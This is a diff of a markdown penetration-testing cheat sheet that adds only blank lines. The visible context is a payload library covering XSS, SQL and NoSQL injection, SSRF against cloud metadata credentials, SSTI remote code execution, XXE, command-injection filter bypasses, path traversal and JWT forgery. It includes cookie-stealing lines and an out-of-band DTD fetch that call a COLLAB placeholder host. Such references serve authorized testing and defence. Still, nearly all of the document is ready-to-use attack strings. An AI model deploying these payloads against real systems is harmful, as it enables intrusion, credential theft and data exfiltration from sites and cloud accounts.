@@ -9,6 +9,7 @@ Complete reference library. Organized by vulnerability class. For authorized tes
 ## XSS Payloads
 
 ### Basic
+
 ```html
 <script>alert(document.domain)</script>
 <img src=x onerror=alert(1)>
@@ -22,6 +23,7 @@ Complete reference library. Organized by vulnerability class. For authorized tes
 ```
 
 ### WAF Bypass
+
 ```html
 <ScRiPt>alert(1)</ScRiPt>
 <img src=x oNeRrOr=alert(1)>
@@ -36,6 +38,7 @@ Complete reference library. Organized by vulnerability class. For authorized tes
 ```
 
 ### Context Escapes
+
 ```html
 <!-- Attribute -->
 " onmouseover="alert(1)
@@ -55,6 +58,7 @@ data:text/html,<script>alert(1)</script>
 ```
 
 ### DOM-Based
+
 ```javascript
 #<img src=x onerror=alert(1)>
 #javascript:alert(1)
@@ -63,6 +67,7 @@ data:text/html,<script>alert(1)</script>
 ```
 
 ### Data Exfiltration
+
 ```javascript
 <script>fetch('https://COLLAB/?c='+document.cookie)</script>
 <img src=x onerror="this.src='https://COLLAB/?c='+document.cookie">
@@ -74,6 +79,7 @@ data:text/html,<script>alert(1)</script>
 ## SQL Injection
 
 ### Detection
+
 ```
 '
 "
@@ -90,6 +96,7 @@ data:text/html,<script>alert(1)</script>
 ```
 
 ### Auth Bypass
+
 ```
 ' OR '1'='1
 ' OR '1'='1'--
@@ -100,6 +107,7 @@ admin' #
 ```
 
 ### Union-Based (MySQL)
+
 ```sql
 ' UNION SELECT NULL--
 ' UNION SELECT NULL,NULL--
@@ -110,12 +118,14 @@ admin' #
 ```
 
 ### Blind Boolean
+
 ```sql
 ' AND SUBSTRING(database(),1,1)='a'--
 ' AND (SELECT COUNT(*) FROM users)>0--
 ```
 
 ### Time-Based
+
 ```sql
 ' AND SLEEP(5)--                    (MySQL)
 '; SELECT pg_sleep(5)--             (PostgreSQL)
@@ -124,6 +134,7 @@ admin' #
 ```
 
 ### Error-Based (MySQL)
+
 ```sql
 ' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))--
 ' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
@@ -142,6 +153,7 @@ admin' #
 ## NoSQL Injection (MongoDB)
 
 ### JSON Body
+
 ```json
 {"username": {"$gt": ""}, "password": {"$gt": ""}}
 {"username": {"$ne": null}, "password": {"$ne": null}}
@@ -151,6 +163,7 @@ admin' #
 ```
 
 ### URL Params
+
 ```
 ?username[$gt]=&password[$gt]=
 ?username[$ne]=invalid&password[$ne]=invalid
@@ -162,6 +175,7 @@ admin' #
 ## SSRF Payloads
 
 ### Cloud Metadata
+
 ```
 http://169.254.169.254/latest/meta-data/                         (AWS)
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
@@ -174,6 +188,7 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01 (Azure)
 ```
 
 ### Internal Services
+
 ```
 http://127.0.0.1:22/     (SSH)
 http://127.0.0.1:3306/   (MySQL)
@@ -185,6 +200,7 @@ http://127.0.0.1:27017/  (MongoDB)
 ```
 
 ### IP Bypass
+
 ```
 http://2130706433/         (decimal)
 http://0x7f000001/         (hex)
@@ -196,6 +212,7 @@ http://①②⑦.⓪.⓪.①/
 ```
 
 ### Protocol Bypass
+
 ```
 file:///etc/passwd
 dict://127.0.0.1:6379/info
@@ -208,6 +225,7 @@ ftp://127.0.0.1/
 ## SSTI (Server-Side Template Injection)
 
 ### Detection (all engines)
+
 ```
 {{7*7}}          → 49 (Jinja2, Twig)
 ${7*7}           → 49 (FreeMarker)
@@ -219,17 +237,20 @@ ${{<%[%'"}}%\.   (polyglot detection)
 ```
 
 ### Jinja2 RCE
+
 ```python
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 {{''.__class__.__mro__[1].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
 ```
 
 ### FreeMarker RCE
+
 ```
 <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
 
 ### Twig
+
 ```
 {{["id"]|map("system")|join}}
 ```
@@ -246,6 +267,7 @@ ${{<%[%'"}}%\.   (polyglot detection)
 ```
 
 ### SSRF via XXE
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]>
@@ -253,6 +275,7 @@ ${{<%[%'"}}%\.   (polyglot detection)
 ```
 
 ### Blind XXE (OOB)
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://COLLAB/evil.dtd"> %xxe;]>
@@ -267,6 +290,7 @@ evil.dtd:
 ```
 
 ### SVG XXE
+
 ```xml
 <?xml version="1.0" standalone="yes"?>
 <!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
@@ -295,6 +319,7 @@ $(id)
 ```
 
 ### Bypass
+
 ```bash
 # Space bypass
 {cat,/etc/passwd}
@@ -325,12 +350,14 @@ w'h'o'am'i
 ```
 
 ### Windows
+
 ```
 ..\..\..\windows\win.ini
 ..%5c..%5c..%5cwindows%5cwin.ini
 ```
 
 ### Null byte (old PHP)
+
 ```
 ../../../etc/passwd%00.jpg
 ```
@@ -356,23 +383,27 @@ javascript:window.location='https://evil.com'
 ## JWT Attacks
 
 ### Algorithm None
+
 ```
 eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.PAYLOAD.
 ```
 
 ### Weak Secret Brute Force
+
 ```bash
 hashcat -a 0 -m 16500 token.jwt /usr/share/wordlists/rockyou.txt
 ```
 Common secrets: `secret`, `password`, `123456`, `jwt_secret`, `your-256-bit-secret`
 
 ### kid Injection
+
 ```json
 {"kid": "../../dev/null"}
 {"kid": "' UNION SELECT 'attacker_secret'--"}
 ```
 
 ### Hasura JWT Forgery (HS512)
+
 ```javascript
 const crypto = require('crypto');
 function base64url(d) { return Buffer.from(d).toString('base64').replace(/\+/g,'-').replace(/\//g,'_').replace(/=/g,''); }
